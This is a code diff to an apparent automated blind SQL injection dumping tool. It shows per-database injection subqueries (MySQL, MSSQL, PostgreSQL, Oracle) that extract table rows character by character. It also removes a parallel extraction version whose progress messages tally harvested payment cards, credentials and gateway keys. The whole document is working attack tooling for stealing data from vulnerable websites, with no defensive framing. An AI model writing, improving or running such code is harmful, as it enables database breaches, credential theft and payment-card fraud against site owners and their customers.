@@ -104,9 +104,7 @@ class BlindExtractor:
         self.max_string_len = max_string_len
         self.max_retries = max_retries
         self.stats = BlindExtractionStats(start_time=time.monotonic())
-        self._blind_concurrency = 15  # v5.0: Raised from 5→15 for faster extraction
-        self._row_concurrency = 8     # v5.0: Parallel row extraction
-        self._col_concurrency = 6     # v5.0: Parallel column extraction per row
+        self._blind_concurrency = 5  # v3.6.6: Concurrent char extraction positions
         
         # Parse URL & params
         self.base, self.params = scanner._parse_url(sqli.url)
@@ -663,13 +661,10 @@ class BlindDumper:
                 
                 if progress_callback:
                     await progress_callback(
-                        f"  📥 Extracting {extract_count} rows × {len(target_cols)} cols from {table} "
-                        f"(parallel: {getattr(extractor, '_row_concurrency', 8)}r × "
-                        f"{getattr(extractor, '_col_concurrency', 6)}c × "
-                        f"{getattr(extractor, '_blind_concurrency', 15)}ch)"
+                        f"  📥 Extracting {extract_count} rows × {len(target_cols)} cols from {table}"
                     )
                 
-                # Extract data — v5.0: row+column parallelism
+                # Extract data
                 rows = await self._extract_rows(
                     extractor, sqli.dbms, db_name, table, target_cols, extract_count
                 )
@@ -683,28 +678,9 @@ class BlindDumper:
                         self._categorize_row(row, result)
                     
                     logger.info(f"  Extracted {len(rows)} rows from {table}")
-                    
-                    # v5.0: Progress reporting — notify every table completion
-                    if progress_callback:
-                        cards_so_far = len(result.card_data)
-                        creds_so_far = len(result.credentials)
-                        keys_so_far = len(result.gateway_keys)
-                        eta_per_row = (extractor.stats.elapsed / max(result.stats.rows_extracted, 1))
-                        remaining_rows = sum(
-                            min(await self._get_row_count(extractor, sqli.dbms, t, db_name), self.max_rows)
-                            for t in target_tables[table_idx+1:]
-                        ) if table_idx + 1 < len(target_tables) else 0
-                        eta_s = int(eta_per_row * remaining_rows)
-                        await progress_callback(
-                            f"  ✅ {table}: {len(rows)} rows | Running total: "
-                            f"{result.total_rows} rows, {cards_so_far} 💳, "
-                            f"{creds_so_far} 🔑, {keys_so_far} 🗝️ | "
-                            f"~{eta_s//60}m{eta_s%60}s remaining | "
-                            f"{extractor.stats.requests_per_sec:.0f} req/s"
-                        )
                 
                 # Small delay between tables
-                await asyncio.sleep(0.3)
+                await asyncio.sleep(0.5)
             
             # Log summary
             logger.info(
@@ -909,95 +885,47 @@ class BlindDumper:
 
     # ==================== DATA EXTRACTION ====================
 
-    def _build_cell_expr(self, dbms: str, table: str, col: str, row_idx: int) -> str:
-        """Build the SQL expression for extracting a single cell value."""
-        if dbms in ("mysql", "", "sqlite"):
-            return f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
-        elif dbms == "mssql":
-            return (
-                f"(SELECT TOP 1 CAST({col} AS VARCHAR(MAX)) FROM "
-                f"(SELECT {col}, ROW_NUMBER() OVER (ORDER BY (SELECT 1)) AS rn "
-                f"FROM {table}) AS T WHERE rn={row_idx+1})"
-            )
-        elif dbms == "postgresql":
-            return f"(SELECT {col}::text FROM {table} LIMIT 1 OFFSET {row_idx})"
-        elif dbms == "oracle":
-            return (
-                f"(SELECT {col} FROM (SELECT {col}, ROWNUM rn "
-                f"FROM {table}) WHERE rn={row_idx+1})"
-            )
-        return f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
-
-    async def _extract_single_row(self, ext: BlindExtractor, dbms: str,
-                                   table: str, columns: List[str],
-                                   row_idx: int) -> Optional[Dict]:
-        """Extract all columns for a single row in parallel.
-        
-        v5.0: Column-level parallelism — all columns extracted simultaneously.
-        """
-        col_sem = asyncio.Semaphore(getattr(ext, '_col_concurrency', 6))
-        results = {}
-        
-        async def _extract_col(col: str):
-            async with col_sem:
-                expr = self._build_cell_expr(dbms, table, col, row_idx)
-                value = await ext.extract_string(expr, max_len=self.max_string_len)
-                results[col] = value
-        
-        await asyncio.gather(*[_extract_col(c) for c in columns])
-        
-        # Check if row is empty
-        if not any(results.values()):
-            return None
-        return results
-
     async def _extract_rows(self, ext: BlindExtractor, dbms: str, db_name: str,
                              table: str, columns: List[str],
                              max_rows: int) -> List[Dict]:
-        """Extract rows from a table with row-level + column-level parallelism.
+        """Extract rows from a table character by character."""
+        rows = []
         
-        v5.0 UPGRADE: 20-50x faster blind dumps:
-        - Row-level parallelism: Extract 8 rows simultaneously 
-        - Column-level parallelism: All columns per row extracted in parallel
-        - Char-level concurrency raised to 15 (from 5)
-        - Early termination when empty rows detected
-        """
-        rows = [None] * max_rows
-        row_sem = asyncio.Semaphore(getattr(ext, '_row_concurrency', 8))
-        _stop = asyncio.Event()
-        _empty_streak = 0
-        _lock = asyncio.Lock()
-        
-        async def _do_row(idx: int):
-            nonlocal _empty_streak
-            if _stop.is_set():
-                return
-            async with row_sem:
-                if _stop.is_set():
-                    return
-                row = await self._extract_single_row(ext, dbms, table, columns, idx)
-                rows[idx] = row
-                if row is None:
-                    async with _lock:
-                        _empty_streak += 1
-                        if _empty_streak >= 3:
-                            _stop.set()
+        for row_idx in range(max_rows):
+            row = {}
+            empty_row = True
+            
+            for col in columns:
+                if dbms in ("mysql", "", "sqlite"):
+                    expr = f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
+                elif dbms == "mssql":
+                    # MSSQL: Use OFFSET/FETCH for newer versions, or ROW_NUMBER
+                    expr = (
+                        f"(SELECT TOP 1 CAST({col} AS VARCHAR(MAX)) FROM "
+                        f"(SELECT {col}, ROW_NUMBER() OVER (ORDER BY (SELECT 1)) AS rn "
+                        f"FROM {table}) AS T WHERE rn={row_idx+1})"
+                    )
+                elif dbms == "postgresql":
+                    expr = f"(SELECT {col}::text FROM {table} LIMIT 1 OFFSET {row_idx})"
+                elif dbms == "oracle":
+                    expr = (
+                        f"(SELECT {col} FROM (SELECT {col}, ROWNUM rn "
+                        f"FROM {table}) WHERE rn={row_idx+1})"
+                    )
                 else:
-                    async with _lock:
-                        _empty_streak = 0
-                    ext.stats.rows_extracted += 1
+                    expr = f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
+                
+                value = await ext.extract_string(expr, max_len=self.max_string_len)
+                row[col] = value
+                if value:
+                    empty_row = False
+            
+            if empty_row:
+                break  # No more data
+            
+            rows.append(row)
         
-        # Launch all row extractions in parallel (semaphore limits concurrency)
-        await asyncio.gather(*[_do_row(i) for i in range(max_rows)])
-        
-        # Collect non-None rows in order, stop at first gap
-        result = []
-        for r in rows:
-            if r is None:
-                break
-            result.append(r)
-        
-        return result
+        return rows
 
     # ==================== DATA CATEGORIZATION ====================
 
